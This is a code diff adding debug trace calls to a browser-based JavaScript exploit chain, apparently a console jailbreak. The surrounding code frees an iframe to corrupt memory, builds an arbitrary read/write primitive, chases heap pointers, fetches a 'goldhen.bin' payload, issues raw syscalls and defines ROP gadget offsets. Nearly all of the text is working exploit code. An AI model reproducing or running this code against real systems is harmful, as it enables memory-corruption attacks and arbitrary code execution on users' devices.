@@ -271,7 +271,9 @@ function run(){
       if(dv.getBigUint64(0x378,true)===marker){ hitMark=true; break; }
     }
     pool=[];
+    _hk("[7a] pool cleared, freeing iframe");
     try{ ifr.contentDocument.fonts.clear(); document.body.removeChild(ifr); }catch(e){}
+    _hk("[7b] iframe freed");
     function readMem(addr,n){
       dv.setUint32(4,n+8,true); dv.setBigUint64(8,addr,true);
       var out=""; for(var ri2=0; ri2<n; ri2++){ var cc=owner.charCodeAt(ri2+shft)&0xff; out+=(cc<16?"0":"")+cc.toString(16); }
@@ -298,6 +300,7 @@ function run(){
     function pq(hex,q){ var v=0n; for(var k=7;k>=0;k--) v=(v<<8n)|BigInt(parseInt(hex.substr(q*16+k*2,2),16)); return v; }
     function isHeap(v){ return v>=0x200100000n && v<0x202000000n && (v & 7n)===0n; }
     function isMod(v){ return v>=0x800000000n && v<0x870000000n; }
+    _hk("[7c] hitMark="+hitMark);
     if(hitMark){
       readBase=readMem(bse,16);
       for(var k=7;k>=0;k--) cssFace=(cssFace<<8n)|BigInt(parseInt(raw.substr(64+k*2,2),16));
@@ -387,6 +390,7 @@ function run(){
         }
       }
       plog("X1408S-CHAIN","cf2=0x"+cfpFound.toString(16)+" view=0x"+viewPtr.toString(16)+" base=0x"+baseAddr.toString(16)+" len="+byteLen.toString()+" buf=0x"+bufferPtr.toString(16));
+      _hk("[7d] pointer chase done buf=0x"+bufferPtr.toString(16));
       if(bufferPtr!==0n){
         var bufferD=readMem(bufferPtr,128);
         plog("X1408S-BUF","d="+bufferD);
@@ -416,6 +420,7 @@ function run(){
               writeBytes:function(addr,arr){ this.setWindow(addr); var o0=Number(addr-this.base); for(var i=0;i<arr.length;i++) this.view.setUint8(o0+i,arr[i]); }
             };
             RW.setWindow(heapBase);
+            _hk("[7e] RW ready, testing");
             var tAddr=B+0x300n;
             RW.write64(tAddr, 0xCAFEBABEDEADBEEFn);
             var t1=RW.read64(tAddr).toString(16);
@@ -427,6 +432,7 @@ function run(){
             plog("X1408S-API","bigLen="+big.byteLength+" base=0x"+RW.base.toString(16));
             plog("X1408S-TEST","hew="+t1+" refc="+t2+" mod="+sigHex+" hew2="+t4+" mod2="+sig2Hex);
             window.RW=RW; window.RW_READY=true;
+            _hk("[7f] RW test passed, goldhen fetch");
             if(!window.__GOLDBIN){
               try{ var gx=new XMLHttpRequest(); gx.open("GET","goldhen.bin?v="+Date.now(),false); gx.overrideMimeType("text/plain; charset=x-user-defined"); gx.send(null); var gt=gx.responseText; var gb=new Uint8Array(gt.length); for(var gi=0;gi<gt.length;gi++) gb[gi]=gt.charCodeAt(gi)&0xff; window.__GOLDBIN=gb; plog("X1408S-GOLDFETCH","len="+gb.length+" h="+Array.prototype.slice.call(gb,0,8).join(",")); }catch(e){ window.__GOLDBIN=null; plog("X1408S-GOLDFETCHERR",String(e)); }
             }
@@ -448,6 +454,7 @@ function run(){
             doSys(5,P398,2n,0n,0n,0n,pg398++);
             var fd398=RW.read64(SCR);
             plog("X1408S-DCE-OPEN","fd=0x"+fd398.toString(16)+" pg="+pg398);
+            _hk("[7g] DCE open fd=0x"+fd398.toString(16));
             if(fd398<0x1000n){
               var z398; for(z398=0;z398<0x60;z398++) RW.write8(U398+BigInt(z398),0);
               RW.write32(U398,0); RW.write32(U398+4n,0x20);
@@ -496,6 +503,7 @@ function run(){
               if(rx>0n && tx>0n && brv===0n && crv===0n && wrv===8n){ scanTxFd=tx; scanRxFd=rx; doSys(3,rx,scanDrain,16n,0n,0n,22); RW.read64(SCR); return true; }
               return false;
             }
+            _hk("[7h] syscall table + ROP ready, entering scan setup");
             var __fastT0=(typeof performance!=="undefined"&&performance.now)?performance.now():Date.now();
             var __ms=function(){ var nw=(typeof performance!=="undefined"&&performance.now)?performance.now():Date.now(); return Math.round(nw-__fastT0); };
             var GD_POP_RDI=bse+0xf7adn, GD_POP_RSI=bse+0xbe855n, GD_POP_RDX=bse+0x181b00n, GD_POP_RCX=bse+0x13e4bn, GD_POP_R8=bse+0x1761991n, GD_POP_R9=bse+34910406n, GD_POP_RAX=bse+0x2ec83n, GD_JMP_RAX=bse+0x82n, GD_MRSP_RDI=bse+0x2b1b02en, GD_MOV_RDX_RAX=bse+0x4826c9n;
